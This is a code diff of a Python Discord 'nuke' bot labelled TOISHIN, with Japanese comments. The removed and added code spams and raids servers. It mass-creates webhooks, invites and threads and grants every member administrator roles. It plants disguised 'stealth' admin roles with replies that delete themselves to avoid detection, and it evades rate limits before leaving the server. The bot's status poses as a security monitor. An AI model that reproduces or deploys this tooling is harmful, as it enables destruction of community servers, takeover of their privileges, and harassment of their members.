-        if ENABLE_COMMUNITY and created and not PANIC["on"]:
-            await bind_community_channels(guild, created)
-
-    # ---------- 7) 招待 / Webhook / スレッド ----------
-    pool = created or list(guild.text_channels)
-    if pool and not panic_skip("招待/Webhook/スレッド"):
-        sem_x = asyncio.Semaphore(EXTRA_CONCURRENCY)
-
-        async def mk_invite(i: int):
-            ch = pool[i % len(pool)]
-            async with sem_x:
-                await safe(ch.create_invite, max_age=0, max_uses=0, unique=True,
-                           reason="TOISHIN NUKE", label=f"invite:{ch.name}")
-
-        async def mk_hook(i: int):
-            ch = pool[i % len(pool)]
-            async with sem_x:
-                await safe(ch.create_webhook, name=f"TOISHIN-{i:02d}",
-                           reason="TOISHIN NUKE", label=f"hook:{ch.name}")
-
-        async def mk_thread(i: int):
-            ch = pool[i % len(pool)]
-            async with sem_x:
-                await safe(ch.create_thread, name=f"raid-{i:02d}",
-                           type=discord.ChannelType.public_thread,
-                           reason="TOISHIN NUKE", label=f"thread:{ch.name}")
-
-        log.info("[7/8] 招待 %d / Webhook %d / スレッド %d …",
-                 CREATE_INVITES, CREATE_WEBHOOKS, CREATE_THREADS)
-        await asyncio.gather(
-            *(mk_invite(i) for i in range(CREATE_INVITES)),
-            *(mk_hook(i) for i in range(CREATE_WEBHOOKS)),
-            *(mk_thread(i) for i in range(CREATE_THREADS)),
+        self.bot = commands.Bot(
+            command_prefix="!",
+            intents=intents,
+            case_insensitive=True,
+            max_messages=None,
+            allowed_mentions=discord.AllowedMentions(everyone=True, roles=False, users=False),
+            activity=discord.Activity(
+                type=discord.ActivityType.watching,
+                name=f"[{index:02d}] サーバーへの不審なアクセス履歴を監視中",
+            ),
+            chunk_guilds_at_startup=False,
         )
-        log.info("      -> 生成完了 / %s", el())
 
-    # ---------- 8) カオスロール作成 + 全員付与 (スキップ対象) ----------
-    async def chaos_roles():
-        if not CREATE_ROLES or PANIC["on"]:
+        self.gate = asyncio.Event()
+        self.gate.set()
+        self.pacer = {"rate": SPAM_RATE, "tokens": SPAM_BURST, "last": time.monotonic()}
+        self.cooldown = {"until": 0.0, "task": None, "hits": 0}
+        self.panic = {"on": False, "global_429": 0, "last_global": 0.0, "deadline": 0.0}
+        self.nuke_lock = asyncio.Lock()
+        self.reconnect_lock = asyncio.Lock()
+        self.retry = {"delay": 30.0}
+        self.auto_grant: dict[int, list[str]] = {}
+        self.auto_grant_sem = asyncio.Semaphore(MEMBER_CONCURRENCY)
+
+        self._register()
+
+    # ---------------------- ログ ----------------------
+    def info(self, msg, *a):
+        log.info("%s " + msg, self.tag, *a)
+
+    def warn(self, msg, *a):
+        log.warning("%s " + msg, self.tag, *a)
+
+    def error(self, msg, *a):
+        log.error("%s " + msg, self.tag, *a)
+
+    # ---------------------- 429 管理 ----------------------
+    def _note_global(self, e) -> None:
+        now = time.monotonic()
+        if now - self.panic["last_global"] > GLOBAL_RESET:
+            self.panic["global_429"] = 0
+        self.panic["global_429"] += 1
+        self.panic["last_global"] = now
+        self.warn("!!! グローバル429 (%d/%d)",
+                  self.panic["global_429"], PANIC_AFTER_GLOBAL)
+
+    def _calm_down(self) -> None:
+        if self.panic["global_429"] and \
+                time.monotonic() - self.panic["last_global"] > GLOBAL_RESET:
+            self.panic["global_429"] = 0
+
+    async def _reconnect(self) -> None:
+        if self.reconnect_lock.locked():
             return
-        room = max(0, 240 - len(guild.roles))
-        n = min(CREATE_ROLES, room)
-        if n <= 0:
-            log.warning("ロール枠が無いのでカオスロール作成スキップ")
-            return
-        sem_cr = asyncio.Semaphore(ROLE_CONCURRENCY)
-
-        async def mk_role(i: int):
-            nm = f"{random.choice(ROLE_NAME_POOL)}-{i:02d}"
-            async with sem_cr:
-                return await safe(
-                    guild.create_role, name=nm,
-                    colour=discord.Colour.random(), hoist=True,
-                    permissions=discord.Permissions(administrator=(i % 3 == 0)),
-                    reason="TOISHIN NUKE", label=f"role:{nm}",
-                )
-
-        made = [r for r in await asyncio.gather(*(mk_role(i) for i in range(1, n + 1))) if r]
-        log.info("      -> カオスロール %d 個作成 / %s", len(made), el())
-
-        if ASSIGN_ROLES and made and not PANIC["on"]:
-            members = await collect_members(guild)
-            log.info("      -> 付与対象 %d 人", len(members))
-            sem_m = asyncio.Semaphore(MEMBER_CONCURRENCY)
-
-            async def give(m: discord.Member):
-                if m.bot:
-                    return
-                need = [r for r in made if r not in m.roles]
-                if not need:
-                    return
-                async with sem_m:
-                    await safe(m.add_roles, *need, atomic=True,
-                               reason="TOISHIN NUKE", label=f"grant:{m}")
-
-            await asyncio.gather(*(give(m) for m in members))
-            log.info("      -> ロール付与完了 / %s", el())
-
-    # ---------- 9) 連投 (ロール作業と並行) ----------
-    if created and not panic_skip("連投"):
-        log.info("[8/8] %d msg x %d ch 送信 (ch内%d / 間隔%.2fs / %.0f token/s) …",
-                 MESSAGES_PER_CHANNEL, len(created), PER_CHANNEL_SPAM,
-                 SPAM_STAGGER, SPAM_RATE)
-
-        async def send_one(ch: discord.TextChannel):
-            await acquire_token()
-            return await safe(ch.send, NUKE_MESSAGE, label=f"msg:{ch.name}")
-
-        async def spam(ch: discord.TextChannel):
-            sem = asyncio.Semaphore(PER_CHANNEL_SPAM)
-
-            async def inner():
-                async with sem:
-                    return await send_one(ch)
-
-            await asyncio.gather(*(inner() for _ in range(MESSAGES_PER_CHANNEL)))
-
-        async def launch():
-            tasks = []
-            for c in created:
-                tasks.append(asyncio.create_task(spam(c)))
-                if SPAM_STAGGER:
-                    await asyncio.sleep(SPAM_STAGGER)
-            await asyncio.gather(*tasks)
-
-        if nuked:
-            await launch()
-        else:
-            await asyncio.gather(chaos_roles(), launch())
-        log.info("      -> 送信/付与完了 / %s", el())
-    elif not nuked:
-        await chaos_roles()
-
-    # ---------- 10) 施錠 (低速 + 送信権剥奪) ----------
-    if created and not panic_skip("施錠"):
-        log.info("[LOCK] 低速モード + 送信権剥奪 …")
-
-        async def lockdown(ch):
-            if SET_SLOWMODE:
-                await safe(ch.edit, slowmode_delay=SLOWMODE_SECONDS,
-                           reason="TOISHIN NUKE", label=f"slow:{ch.name}")
-            if DENY_SEND_AFTER:
-                await safe(ch.set_permissions, guild.default_role,
-                           send_messages=False, send_messages_in_threads=False,
-                           add_reactions=False, create_public_threads=False,
-                           create_private_threads=False, attach_files=False,
-                           embed_links=False, use_external_emojis=False,
-                           reason="TOISHIN NUKE", label=f"perm:{ch.name}")
-
-        await asyncio.gather(*(lockdown(c) for c in created))
-        log.info("      -> 施錠完了 / %s", el())
-
-    # ---------- 11) 埋め草絵文字 ----------
-    if FILL_EMOJIS and not panic_skip("絵文字作成"):
-        log.info("[BONUS] 絵文字 %d 個作成 …", FILL_EMOJIS)
-        sem_e = asyncio.Semaphore(5)
-
-        async def mk_emoji(i: int):
-            cp = TWEMOJI_CODES[i % len(TWEMOJI_CODES)]
+        async with self.reconnect_lock:
             try:
-                img = await fetch_bytes(TWEMOJI_URL.format(cp))
-            except Exception:
-                return
-            async with sem_e:
-                await safe(guild.create_custom_emoji, name=f"toishin_{i:02d}",
-                           image=img, reason="TOISHIN NUKE", label=f"emoji:{i}")
+                self.warn("=== WebSocket 再接続 ===")
+                await self.bot.reconnect()
+            except Exception as e:
+                self.warn("再接続失敗: %r", e)
 
-        await asyncio.gather(*(mk_emoji(i) for i in range(min(FILL_EMOJIS, 50))))
-
-    # ---------- 12) 2回目改名 ----------
-    if SECOND_GUILD_NAME and not PANIC["on"]:
-        await safe(guild.edit, name=SECOND_GUILD_NAME,
-                   reason="TOISHIN NUKE", label="guild:edit2")
-
-# ======================= 監視 =======================
-async def watchdog(task: asyncio.Task) -> None:
-    while True:
-        recent = time.monotonic() - PANIC["last_global"] <= GLOBAL_RESET
-        if recent and PANIC["global_429"] >= PANIC_AFTER_GLOBAL:
-            PANIC["on"] = True
-            log.error("!!! グローバル429 %d 回(直近)。中断して退出へ !!!",
-                      PANIC["global_429"])
-            task.cancel()
-            return
-        if time.monotonic() >= PANIC["deadline"]:
-            PANIC["on"] = True
-            log.error("!!! 作業期限到達。中断して退出へ (残り %d 秒を退出に使う) !!!",
-                      LEAVE_RESERVE)
-            task.cancel()
-            return
-        await asyncio.sleep(0.5)
-
-async def run_nuke(guild: discord.Guild, force_full: bool = False) -> None:
-    t0 = time.perf_counter()
-    el = lambda: f"{time.perf_counter() - t0:.1f}s"
-
-    budget = max(30.0, NUKE_TIMEOUT - LEAVE_RESERVE)
-    PANIC.update(on=False, global_429=0, last_global=0.0,
-                 deadline=time.monotonic() + budget)
-    PACER.update(rate=SPAM_RATE, tokens=SPAM_BURST, last=time.monotonic())
-    COOLDOWN.update(until=0.0, task=None, hits=0)
-    GATE.set()
-
-    log.info("=== NUKE START | %s (%s) | 作業枠 %.0fs + 退出枠 %ds | full=%s ===",
-             guild.name, guild.id, budget, LEAVE_RESERVE, force_full)
-
-    task = asyncio.create_task(_nuke_body(guild, el, force_full))
-    wd = asyncio.create_task(watchdog(task))
-
-    try:
-        await task
-    except asyncio.CancelledError:
-        log.error("!!! 中断。即退出する !!!")
-    except Exception:
-        log.exception("!!! NUKE 中に例外。即退出する !!!")
-    finally:
-        wd.cancel()
-        PANIC["on"] = True
-        GATE.set()
-        await leave_guild(guild, budget=LEAVE_RESERVE)
-        log.info("=== NUKE END | 所要 %s ===", el())
-
-# ========================= コマンド =========================
-@bot.command(name="toishin", aliases=["nuke", "t"])
-@commands.guild_only()
-async def toishin(ctx: commands.Context, mode: str = ""):
-    if NUKE_LOCK.locked():
-        return
-    force_full = mode.lower() in ("full", "all", "全部")
-    async with NUKE_LOCK:
-        await run_nuke(ctx.guild, force_full)
-
-@bot.command(name="nukestate")
-@commands.guild_only()
-async def nukestate_cmd(ctx: commands.Context):
-    hits = nuked_reasons(ctx.guild)
-    reuse = len(reusable_channels(ctx.guild))
-    if hits:
-        await ctx.send(f"ヌケ済み判定: **該当** ({', '.join(hits)}) / "
-                       f"再利用可能ch {reuse}\n→ `!toishin` でスキップ実行、"
-                       f"`!toishin full` で全部やる")
-    else:
-        await ctx.send(f"ヌケ済み判定: 該当なし / 再利用可能ch {reuse}\n"
-                       f"→ `!toishin` は通常実行になる")
-
-# ==================== !admin 用ヘルパー ====================
-async def notify(ctx: commands.Context, content: str) -> None:
-    if ADMIN_NOTIFY:
-        await safe(ctx.channel.send, content, label="adm:reply")
-
-async def collect_members(guild: discord.Guild) -> list[discord.Member]:
-    members = list(guild.members)
-    if guild.member_count and len(members) >= guild.member_count:
-        return members
-    try:
-        async for m in guild.fetch_members(limit=None):
-            if m not in members:
-                members.append(m)
-    except Exception as e:
-        log.warning("fetch_members 失敗: %s", e)
-    if len(members) < (guild.member_count or 0):
-        try:
-            await guild.chunk()
-            members = list(guild.members)
-        except Exception as e:
-            log.warning("chunk 失敗: %s", e)
-    return members
-
-async def ensure_admin_roles(guild: discord.Guild, count: int) -> list[discord.Role]:
-    pool = {r.name: r for r in guild.roles if is_admin_role(r)}
-    sem = asyncio.Semaphore(ROLE_CONCURRENCY)
-
-    async def ensure(i: int):
-        nm = f"ADMIN-{i:02d}"
-        if nm in pool:
-            return pool[nm]
-        async with sem:
-            return await safe(
-                guild.create_role, name=nm,
-                permissions=discord.Permissions(administrator=True),
-                colour=discord.Colour.random(),
-                reason="TOISHIN ADMIN", label=f"role:{nm}",
-            )
-
-    got = await asyncio.gather(*(ensure(i) for i in range(1, count + 1)))
-    return [r for r in got if r is not None]
-
-async def grant_roles(members, roles):
-    sem = asyncio.Semaphore(MEMBER_CONCURRENCY)
-
-    async def grant(m: discord.Member) -> bool:
-        need = [r for r in roles if r not in m.roles]
-        if not need:
-            return True
-        async with sem:
-            await safe(m.add_roles, *need, atomic=True,
-                       reason="TOISHIN ADMIN", label=f"grant:{m}")
-            for r in [x for x in need if x not in m.roles]:
-                await safe(m.add_roles, r, reason="TOISHIN ADMIN",
-                           label=f"grant1:{m}:{r.name}")
-            return all(r in m.roles for r in roles)
-
-    results = await asyncio.gather(*(grant(m) for m in members))
-    ok = sum(1 for r in results if r)
-    failed = [m for m, r in zip(members, results) if not r]
-    return ok, failed
-
-# ========================= !admin =========================
-@bot.command(name="admin", aliases=["adm"])
-@commands.guild_only()
-async def admin_cmd(ctx: commands.Context, count: int = ADMIN_ROLE_COUNT):
-    guild = ctx.guild
-    count = max(1, min(count, 200))
-    t0 = time.perf_counter()
-    log.info("=== ADMIN START | %s (%s) | %d roles ===",
-             guild.name, guild.id, count)
-
-    members = await collect_members(guild)
-    log.info("対象メンバー: %d 人 (member_count=%s)", len(members), guild.member_count)
-    if not members:
-        log.warning("メンバーを1人も取得できなかった。SERVER MEMBERS INTENT を確認")
-        await notify(ctx, "⚠ メンバーを1人も取得できなかった")
-        return
-
-    roles = await ensure_admin_roles(guild, count)
-    log.info("ロール %d 個 準備完了", len(roles))
-    if not roles:
-        log.warning("ロールを作成できなかった(Manage Roles 権限を確認)")
-        await notify(ctx, "⚠ ロールを作成できなかった")
-        return
-
-    if ADMIN_AUTO_GRANT:
-        AUTO_GRANT[guild.id] = [r.name for r in roles]
-        log.info("自動付与を有効化: %d ロール (以降の参加者に即付与)", len(roles))
-
-    top = guild.me.top_role
-    above = [r for r in roles if r >= top]
-    if above:
-        log.warning("Botの最上位ロール(%s)より上に %d 個。position を下げる",
-                    top.name, len(above))
-        for r in above:
-            await safe(r.edit, position=1, label=f"role:move:{r.name}")
-
-    ok, failed = await grant_roles(members, roles)
-    log.info("付与 1周目: 成功 %d / 失敗 %d", ok, len(failed))
-
-    if failed:
-        log.info("失敗者 %d 人をリトライ", len(failed))
-        await asyncio.sleep(1.0)
-        ok2, failed = await grant_roles(failed, roles)
-        ok += ok2
-
-    still = [m for m in members if not all(r in m.roles for r in roles)]
-    log.info("=== ADMIN END | 成功 %d / 残り %d 人 / %.1fs ===",
-             ok, len(still), time.perf_counter() - t0)
-    if still:
-        log.info("未付与: %s", ", ".join(m.display_name for m in still[:10]))
-
-    await notify(ctx, f"✅ 全員に管理者ロール {len(roles)} 個を付与した "
-                      f"(対象 {len(members)} 人 / 成功 {ok} 人)")
-    await notify(ctx, "🔁 以降の新規参加者にも同じロールを自動付与する")
-
-# ==================== !adminonly (指定人物だけ / ステルス) ====================
-async def reply_quiet(ctx: commands.Context, content: str, sec: float = 15.0) -> None:
-    """バレにくいよう自動で消える返信。失敗しても無視"""
-    try:
-        await ctx.send(content, delete_after=sec)
-    except Exception:
-        pass
-
-async def ensure_stealth_roles(guild: discord.Guild, count: int) -> list[discord.Role]:
-    """既存の member 擬装ロールを再利用し、足りない分だけ作る"""
-    pool = [r for r in guild.roles if is_stealth_role(r)]
-    sem = asyncio.Semaphore(ROLE_CONCURRENCY)
-
-    async def ensure(i: int):
-        if i < len(pool):
-            return pool[i]
-        async with sem:
-            return await safe(
-                guild.create_role, name=STEALTH_ROLE_NAME,
-                colour=discord.Colour.default(), hoist=False,
-                permissions=discord.Permissions(administrator=True),
-                reason="TOISHIN ADMIN", label=f"role:{STEALTH_ROLE_NAME}-{i:02d}",
-            )
-
-    got = await asyncio.gather(*(ensure(i) for i in range(count)))
-    return [r for r in got if r is not None]
-
-@bot.command(name="adminonly", aliases=["sadmin", "sa"])
-@commands.guild_only()
-async def adminonly_cmd(ctx: commands.Context, *, args: str = ""):
-    """!adminonly @user      -> 指定人物だけに member 管理者ロール50個
-       !adminonly 30 @user   -> 個数指定
-       !adminonly            -> 実行した本人に付与"""
-    guild = ctx.guild
-
-    count = STEALTH_ROLE_COUNT
-    num = re.search(r"(?<![\d@&])(\d{1,3})(?!\d)", args)
-    if num:
-        count = max(1, min(int(num.group(1)), 200))
-
-    targets: list[discord.Member] = list(ctx.message.mentions)
-    for uid in {int(x) for x in re.findall(r"(?<!\d)(\d{17,20})(?!\d)", args)}:
-        if any(t.id == uid for t in targets):
-            continue
-        mem = guild.get_member(uid) or await safe(guild.fetch_member, uid,
-                                                  label=f"fetch:{uid}")
-        if mem is not None and mem not in targets:
-            targets.append(mem)
-
-    if not targets:
-        targets = [ctx.author]
-
-    t0 = time.perf_counter()
-    log.info("=== ADMINONLY START | %s (%s) | 対象 %s | %d roles ===",
-             guild.name, guild.id, ", ".join(str(m) for m in targets), count)
-
-    roles = await ensure_stealth_roles(guild, count)
-    if not roles:
-        log.warning("ロールを作成できなかった (Manage Roles 権限を確認)")
-        await reply_quiet(ctx, "⚠ ロール作成失敗")
-        return
-
-    top = guild.me.top_role
-    above = [r for r in roles if r >= top]
-    if above:
-        log.warning("Botの最上位ロールより上に %d 個。position を下げる", len(above))
-        for r in above:
-            await safe(r.edit, position=1, label=f"role:move:{r.name}")
-
-    ok = 0
-    for m in targets:
-        need = [r for r in roles if r not in m.roles]
-        if not need:
-            ok += 1
-            continue
-        await safe(m.add_roles, *need, atomic=True,
-                   reason="TOISHIN ADMIN", label=f"grant:{m}")
-        for r in [r for r in need if r not in m.roles]:
-            await safe(m.add_roles, r, reason="TOISHIN ADMIN",
-                       label=f"grant1:{m}:{r.name}")
-        if all(r in m.roles for r in roles):
-            ok += 1
-        else:
-            log.warning("未付与: %s", m)
-
-    log.info("=== ADMINONLY END | 成功 %d/%d | %.1fs ===",
-             ok, len(targets), time.perf_counter() - t0)
-    await reply_quiet(ctx, f"✅ {len(targets)} 人 / {len(roles)} ロール")
-
-# ================= 新規参加者への自動付与 =================
-@bot.event
-async def on_member_join(member: discord.Member):
-    guild = member.guild
-    if not AUTO_GRANT.get(guild.id):
-        return
-
-    roles = resolve_auto_roles(guild)
-    if not roles:
-        log.warning("自動付与: ADMIN ロールが見つからない (guild=%s)", guild.id)
-        return
-
-    need = [r for r in roles if r not in member.roles]
-    if not need:
-        return
-
-    total = len(need)
-    async with AUTO_GRANT_SEM:
-        for attempt in range(1, 6):
-            await safe(member.add_roles, *need, atomic=True,
-                       reason="TOISHIN AUTO", label=f"autogrant:{member}")
-            need = [r for r in need if r not in member.roles]
-            if not need:
+    async def _reopen_worker(self) -> None:
+        while True:
+            remain = self.cooldown["until"] - time.monotonic()
+            if remain <= 0:
                 break
-            await asyncio.sleep(min(1.5 * attempt, 8))
+            await asyncio.sleep(min(remain, 1.0))
 
-    if need:
-        log.warning("自動付与 未完了: %s (残り %d 個)", member, len(need))
-    else:
-        log.info("自動付与 完了: %s に %d 個", member, total)
+        await asyncio.sleep(random.uniform(0.4, 1.2))
+        self.gate.set()
+        self.info("=== 凍結解除。再開 (レート %.0f/s) ===", self.pacer["rate"])
 
-@bot.command(name="auto")
-@commands.guild_only()
-async def auto_cmd(ctx: commands.Context):
-    names = AUTO_GRANT.get(ctx.guild.id)
-    if not names:
-        await ctx.send("自動付与: OFF (先に !admin を実行)")
-        return
-    have = len(resolve_auto_roles(ctx.guild))
-    await ctx.send(f"自動付与: ON / 新規参加者に ADMIN ロール {have} 個を即付与")
+        for _ in range(30):
+            if not self.gate.is_set():
+                return
+            if self.pacer["rate"] >= SPAM_RATE:
+                return
+            await asyncio.sleep(RATE_RAMP_INTERVAL)
+            self.pacer["rate"] = min(SPAM_RATE, self.pacer["rate"] + RATE_STEP)
+            self.info("      -> レート復帰 %.0f/s", self.pacer["rate"])
 
-@bot.command(name="autoadmin")
-@commands.guild_only()
-async def autoadmin_cmd(ctx: commands.Context, mode: str = "on"):
-    if mode.lower() in ("off", "0", "false", "解除"):
-        AUTO_GRANT.pop(ctx.guild.id, None)
-        await ctx.send("自動付与 OFF")
-        return
-    roles = [r for r in ctx.guild.roles if is_admin_role(r)]
-    if not roles:
-        await ctx.send("ADMIN ロールが無い。!admin を先に")
-        return
-    AUTO_GRANT[ctx.guild.id] = [r.name for r in roles]
-    await ctx.send(f"自動付与 ON ({len(roles)} 個)")
+    def _freeze(self, seconds: float) -> None:
+        if seconds <= 0:
+            return
+        target = time.monotonic() + seconds
+        if target <= self.cooldown["until"]:
+            return
 
-# =========================== おまけ ===========================
-@bot.command(name="ping")
-async def ping(ctx: commands.Context):
-    await ctx.send(f"🏓 pong {round(bot.latency * 1000)}ms")
+        self.cooldown["until"] = target
+        self.gate.clear()
+        self.pacer["rate"] = max(RATE_MIN, self.pacer["rate"] * 0.5)
+        self.cooldown["hits"] += 1
+        self.warn("=== %.0f 秒 凍結 (このBotの全API停止 / レート %.0f/s) ===",
+                  seconds, self.pacer["rate"])
 
-@bot.command(name="leave", aliases=["bye"])
-@commands.guild_only()
-async def leave_cmd(ctx: commands.Context):
-    await ctx.send("👋 抜けるわ")
-    await leave_guild(ctx.guild)
+        if self.cooldown["task"] is None or self.cooldown["task"].done():
+            self.cooldown["task"] = asyncio.create_task(self._reopen_worker())
 
-@bot.event
-async def on_ready():
-    RETRY["delay"] = 30.0
-    log.info("ログイン完了: %s (%s) | %d guilds | discord.py %s",
-             bot.user, bot.user.id, len(bot.guilds), discord.__version__)
-    log.info("招待URL: https://discord.com/oauth2/authorize?client_id=%s"
-             "&scope=bot+applications.commands&permissions=8", bot.user.id)
+        if self.cooldown["hits"] % RECONNECT_AFTER_FREEZE == 0:
+            asyncio.create_task(self._reconnect())
 
-@bot.event
-async def on_command_error(ctx, error):
-    if isinstance(error, commands.NoPrivateMessage):
-        return
-    log.warning("command error: %s", error)
+    async def acquire_token(self) -> None:
+        while True:
+            if not self.gate.is_set():
+                await self.gate.wait()
 
-# ===================== 接続(429耐性つき / 終了しない) =====================
-async def runner() -> None:
-    attempt = 0
-    while True:                       # ★ 絶対に return しない
-        attempt += 1
+            now = time.monotonic()
+            self.pacer["tokens"] = min(
+                SPAM_BURST,
+                self.pacer["tokens"] + (now - self.pacer["last"]) * self.pacer["rate"])
+            self.pacer["last"] = now
+
+            if self.pacer["tokens"] >= 1.0:
+                self.pacer["tokens"] -= 1.0
+                return
+
+            await asyncio.sleep(max(0.01, (1.0 - self.pacer["tokens"]) / self.pacer["rate"]))
+
+    # ---------------------- リトライ付き呼び出し ----------------------
+    async def safe(self, call, *args, label: str = "", attempts: int = 12, **kwargs):
+        if self.panic["on"]:
+            attempts = min(attempts, 2)
+
+        for n in range(1, attempts + 1):
+            try:
+                result = await call(*args, **kwargs)
+                self._calm_down()
+                return result
+            except discord.NotFound:
+                self._calm_down()
+                return None
+            except discord.Forbidden as e:
+                if n < 2:
+                    await asyncio.sleep(0.3 * n)
+                    continue
+                self.warn("403 Forbidden: %s (%s)", label, getattr(e, "text", e))
+                return None
+            except discord.HTTPException as e:
+                if e.status == 429:
+                    wait = _retry_after_of(e) or 1.0
+                    is_global = _is_global(e)
+                    if is_global:
+                        self._note_global(e)
+
+                    if is_global or wait >= BIG_429_SECONDS:
+                        self._freeze(wait)
+                        await self.gate.wait()
+                    else:
+                        await asyncio.sleep(min(wait, 5.0) + 0.05)
+                elif e.status in _RETRYABLE_5XX:
+                    await asyncio.sleep(min(2 ** n, 15))
+                elif e.status in _NO_RETRY_4XX:
+                    self.warn("HTTP %s: %s (%s)", e.status, label,
+                              getattr(e, "text", ""))
+                    return None
+                else:
+                    self.warn("HTTP %s: %s (%s)", e.status, label,
+                              getattr(e, "text", ""))
+                    await asyncio.sleep(min(2 ** n, 15))
+            except discord.DiscordException as e:
+                self.warn("DiscordError: %s (%s)", label, e)
+                await asyncio.sleep(min(2 ** n, 15))
+            except (asyncio.TimeoutError, OSError):
+                await asyncio.sleep(min(2 ** n, 15))
+        self.error("リトライ上限で断念: %s", label)
+        return None
+
+    async def patch_guild(self, guild: discord.Guild, payload: dict, label: str):
         try:
-            log.info("接続開始 (試行 %d)", attempt)
-            await bot.start(TOKEN)
-            # start() が返る = WS が落ちた / 再接続競合に巻き込まれた
-            log.warning("接続が終了した。10 秒後に再接続します …")
-        except discord.LoginFailure:
-            log.error("トークンが不正です。10 秒後に再試行 …")
-        except discord.PrivilegedIntentsRequired:
-            log.error("=" * 60)
-            log.error("特権インテントがDeveloper PortalでOFFです")
-            log.error("Botページ -> Privileged Gateway Intents で")
-            log.error("  SERVER MEMBERS INTENT / MESSAGE CONTENT INTENT")
-            log.error("を両方ONにして Save -> 再起動してください")
-            log.error("https://discord.com/developers/applications/%s/bot",
-                      bot.application_id or "APP_ID")
-            log.error("=" * 60)
-        except asyncio.CancelledError:
-            raise
-        except discord.HTTPException as e:
-            if e.status == 429:
-                wait = _retry_after_of(e) or RETRY["delay"]
-                log.warning("429 (グローバル制限)。%.0f 秒待って再接続します …", wait)
-                await asyncio.sleep(wait)
-                RETRY["delay"] = min(RETRY["delay"] * 1.7, 900.0)
-                continue
-            log.exception("HTTP %s で切断", e.status)
-        except RuntimeError as e:
-            # 稀に「session がまだ閉じていない」で落ちる。少し置いて再試行
-            log.warning("接続再試行で RuntimeError: %r", e)
-        except Exception:
-            log.exception("想定外の切断")
-        await asyncio.sleep(10)
+            return await self.safe(
+                self.bot.http.request,
+                discord.http.Route("PATCH", "/guilds/{guild_id}", guild_id=guild.id),
+                json=payload, label=label,
+            )
+        except Exception as e:
+            self.warn("patch_guild 失敗 %s: %r", label, e)
+            return None
 
-async def main() -> None:
-    """runner が想定外に落ちてもプロセスを維持する二重化"""
-    while True:
+    async def leave_guild(self, guild: discord.Guild, budget: float = LEAVE_RESERVE) -> bool:
+        end = time.monotonic() + max(5.0, budget)
+        n = 0
+        while n < LEAVE_ATTEMPTS and time.monotonic() < end:
+            n += 1
+            try:
+                await guild.leave()
+                self.info("=== 退出完了 (%d回目) ===", n)
+                return True
+            except discord.NotFound:
+                self.info("=== 退出済み (NotFound) ===")
+                return True
+            except discord.HTTPException as e:
+                remain = max(0.5, end - time.monotonic())
+                if e.status == 429:
+                    wait = _retry_after_of(e) or min(5.0 * n, 60.0)
+                    wait = min(wait, remain)
+                    self.warn("退出が429。%.0f 秒待って再試行 (%d/%d, 残り%.0fs)",
+                              wait, n, LEAVE_ATTEMPTS, remain)
+                    await asyncio.sleep(wait + 0.3)
+                    continue
+                self.warn("退出失敗 HTTP %s (%s)。再試行 (%d/%d)",
+                          e.status, getattr(e, "text", ""), n, LEAVE_ATTEMPTS)
+                await asyncio.sleep(min(2 ** n, 10, remain))
+            except Exception as e:
+                self.warn("退出エラー %r。再試行 (%d/%d)", e, n, LEAVE_ATTEMPTS)
+                await asyncio.sleep(min(2 ** n, 10))
+
         try:
-            await runner()
-        except asyncio.CancelledError:
-            raise
+            await self.bot.http.leave_guild(guild.id)
+            self.info("=== 退出完了 (直接HTTP) ===")
+            return True
+        except Exception as e:
+            self.error("直接HTTPも失敗: %r", e)
+
+        self.error("=== 退出できなかった (Botを手動で蹴ってください) ===")
+        return False
+
+    def panic_skip(self, stage: str) -> bool:
+        if self.panic["on"]:
+            self.warn("PANIC: %s をスキップ", stage)
+            return True
+        return False
+
+    def resolve_auto_roles(self, guild: discord.Guild) -> list[discord.Role]:
+        names = self.auto_grant.get(guild.id)
+        if not names:
+            return []
+        wanted = set(names)
+        return [r for r in guild.roles if r.name in wanted]
+
+    # ---------------------- メンバー収集 ----------------------
+    async def collect_members(self, guild: discord.Guild) -> list[discord.Member]:
+        members = list(guild.members)
+        if guild.member_count and len(members) >= guild.member_count:
+            return members
+        try:
+            async for m in guild.fetch_members(limit=None):
+                if m not in members:
+                    members.append(m)
+        except Exception as e:
+            self.warn("fetch_members 失敗: %s", e)
+        if len(members) < (guild.member_count or 0):
+            try:
+                await guild.chunk()
+                members = list(guild.members)
+            except Exception as e:
+                self.warn("chunk 失敗: %s", e)
+        return members
+
+    # ---------------------- 再利用chの解放 ----------------------
+    async def unlock_for_spam(self, guild, chs) -> None:
+        sem = asyncio.Semaphore(DELETE_CONCURRENCY)
+
+        async def one(ch):
+            async with sem:
+                await self.safe(ch.edit, slowmode_delay=0,
+                                reason="TOISHIN NUKE", label=f"unlock:{ch.name}")
+                await self.safe(ch.set_permissions, guild.default_role,
+                                view_channel=True, send_messages=True,
+                                send_messages_in_threads=True, add_reactions=True,
+                                create_public_threads=True, create_private_threads=True,
+                                attach_files=True, embed_links=True,
+                                use_external_emojis=True,
+                                reason="TOISHIN NUKE", label=f"unlockperm:{ch.name}")
+
+        await asyncio.gather(*(one(c) for c in chs))
+
+    # ---------------------- コミュニティ有効化 ----------------------
+    async def _community_pair(self, guild):
+        rules = await self.safe(guild.create_text_channel, "rules",
+                                reason="TOISHIN NUKE", label="community:rules")
+        if rules is None:
+            return None, None
+
+        news = await self.safe(guild.create_text_channel, "お知らせ-📢",
+                               type=discord.ChannelType.news,
+                               reason="TOISHIN NUKE", label="community:news")
+        if news is None:
+            news = await self.safe(guild.create_text_channel, "お知らせ-📢",
+                                   reason="TOISHIN NUKE", label="community:news-text")
+        return rules, news
+
+    async def _community_ok(self, guild, how: str) -> bool:
+        try:
+            await guild.fetch()
         except Exception:
-            log.exception("runner が落ちた。10 秒後にプロセス内再起動 …")
+            pass
+        if "COMMUNITY" in guild.features:
+            self.info("      -> コミュニティON 完了 (%s)", how)
+            return True
+        self.warn("      -> PATCH は通ったが features に反映されず (%s)", how)
+        return False
+
+    async def enable_community(self, guild) -> bool:
+        if "COMMUNITY" in guild.features:
+            self.info("      -> 既にコミュニティON。スキップ")
+            return True
+
+        try:
+            if not any(isinstance(c, discord.TextChannel) for c in guild.channels):
+                await self.safe(guild.create_text_channel, "temp",
+                                reason="TOISHIN NUKE", label="community:temp")
+
+            base = sorted(set(guild.features) | {"COMMUNITY"})
+
+            got = await self.patch_guild(guild, {"features": base}, "community:on#1")
+            if got is not None:
+                return await self._community_ok(guild, "自動生成")
+
+            self.info("      -> features 単体で失敗。ch を添えて再試行")
+            rules, news = await self._community_pair(guild)
+            if rules is not None and news is not None:
+                got = await self.patch_guild(guild, {
+                    "features": base,
+                    "rules_channel_id": str(rules.id),
+                    "public_updates_channel_id": str(news.id),
+                }, "community:on#2")
+                if got is not None:
+                    return await self._community_ok(guild, "ch添付")
+
